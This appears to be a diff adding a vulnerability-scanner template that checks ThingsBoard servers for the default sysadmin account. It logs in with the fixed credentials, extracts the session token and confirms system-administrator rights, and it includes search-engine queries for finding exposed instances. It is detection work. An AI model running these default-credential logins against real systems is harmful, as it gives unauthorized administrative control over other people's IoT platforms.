@@ -1,0 +1,80 @@
+id: thingsboard-default-login
+
+info:
+  name: ThingsBoard - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    ThingsBoard before 4.4 contains a default login caused by the installer seeding the system administrator account sysadmin@thingsboard.org with the fixed password sysadmin and no forced change, letting remote attackers obtain a SYS_ADMIN token and manage tenants, tenant administrators and platform settings.
+  reference:
+    - https://thingsboard.io/docs/samples/demo-account/
+    - https://thingsboard.io/docs/user-guide/install/docker/
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+    cpe: cpe:2.3:a:thingsboard:thingsboard:*:*:*:*:*:*:*:*
+  metadata:
+    verified: true
+    max-request: 2
+    vendor: thingsboard
+    product: thingsboard
+    shodan-query: http.title:"ThingsBoard"
+    fofa-query: title="ThingsBoard" || body="ThingsBoard"
+  tags: thingsboard,iot,default-login
+
+variables:
+  username: "sysadmin@thingsboard.org"
+  password: "sysadmin"
+
+flow: http(1) && http(2)
+
+http:
+  - raw:
+      - |
+        POST /api/auth/login HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+
+        {"username":"{{username}}","password":"{{password}}"}
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        internal: true
+        dsl:
+          - 'regex("\"token\"\\s*:\\s*\"eyJ", body)'
+          - 'regex("\"refreshToken\"\\s*:\\s*\"eyJ", body)'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
+
+    extractors:
+      - type: regex
+        name: token
+        part: body
+        group: 1
+        regex:
+          - '"token"\s*:\s*"(eyJ[A-Za-z0-9_.-]+)"'
+        internal: true
+
+  - raw:
+      - |
+        GET /api/auth/user HTTP/1.1
+        Host: {{Hostname}}
+        X-Authorization: Bearer {{token}}
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'regex("\"authority\"\\s*:\\s*\"SYS_ADMIN\"", body)'
+          - 'regex("\"email\"\\s*:\\s*\"sysadmin@thingsboard\\.org\"", body)'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
+# digest: 4a0a00473045022100b1fcc659e6eae8b57b2724189501eb02cc51fffea4385777f3f0aac60727c04502202356350366c9936b7419a0633e8f7c630e1f1cba953655bf6a999fd0fb4f491a:922c64590222798bb761d5b6d8e72950
